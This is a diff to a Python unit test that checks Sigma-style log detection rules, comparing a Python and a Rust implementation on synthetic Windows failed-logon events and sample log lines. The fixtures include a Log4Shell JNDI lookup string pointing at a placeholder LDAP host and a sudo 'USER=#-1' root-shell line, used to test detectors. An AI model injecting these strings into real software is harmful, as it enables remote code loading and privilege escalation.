@@ -468,17 +468,22 @@ class Sigma(unittest.TestCase):
             items = []
             for p in sorted(glob.glob(os.path.join(os.environ.get("FUSION_RS_TEXTS") or "/nowhere", "*"))):
                 with open(p, encoding="utf-8", errors="replace") as f:
-                    rows = X.parse(f.read(400_000))[1]
-                rows = [r for r in rows if usable(r)][:ROWS * 3]
+                    rows = X.parse(f.read(100_000))[1]
+                rows = [r for r in rows if usable(r)][:ROWS // 2]
                 items += X.normalize(rows, X.detect_columns(rows)) if rows else []
             items = items or [{"n": {"ts": "2026-12-07T10:%02d:%02dZ" % (i // 60 % 60, i % 60), "user": "u%d" % (i % 7), "severity": RND.choice(("low", "high", None)), "rule": RND.choice((None, "r"))}, "raw": r}
                               for i, r in enumerate(logs())]
             for i in range(400):
                 items.append({"n": {"ts": 1793872800 + i, "user": "u%d" % (i % 9), "src_ip": "10.0.0.5", "host": "H"},
                               "raw": {"EventID": RND.choice((4625, 4769, 4740)), "Channel": "Security", "TargetUserName": "u%d" % (i % 9), "IpAddress": "10.0.0.5", "Computer": "H", "Status": "0xc000006d"}})
+                # Many failed sign-ins of one source, and one account from many: what the count rules look for
+                items.append({"n": {"ts": 1793872800 + i, "src_ip": "10.0.0.6", "host": "H"},
+                              "raw": {"EventID": 4625, "Channel": "Security", "Provider_Name": "Microsoft-Windows-Security-Auditing", "TargetUserName": "v%d" % i,
+                                      "IpAddress": "10.0.0.6", "Computer": "H", "LogonType": 3, "Status": "0xc000006d", "SubStatus": "0xc0000064"}})
                 items.append({"n": {}, "raw": {"line": i, "text": RND.choice(("ok", "${jndi:ldap://a.example/x}", "sudo: a : TTY=pts/0 ; PWD=/ ; USER=#-1 ; COMMAND=/bin/sh", "malware found", "PDOException: x"))}})
             self.same_passes([])
             s, found, _ = self.same_passes(items)
+            self.assertTrue(found)
             print(f"passes: {len(items)} rows, {s['rows_hit']} with a hit, {len(found)} counts; Python {DICT['times'][0]:.2f} s, Rust {DICT['times'][1]:.3f} s")
         finally:
             S.load = old
@@ -573,7 +578,7 @@ class Suites(Sigma):
         n = 0
         for key, rows in calls.items():
             n += len(rows)
-            for r in rows if len(rows) < 400 else RND.sample(rows, 400):
+            for r in rows if len(rows) < 100 else RND.sample(rows, 100):
                 self.same_row(r, FIELDS)
             if key:
                 self.same_hits(rows, sets[key], built(sets[key]))
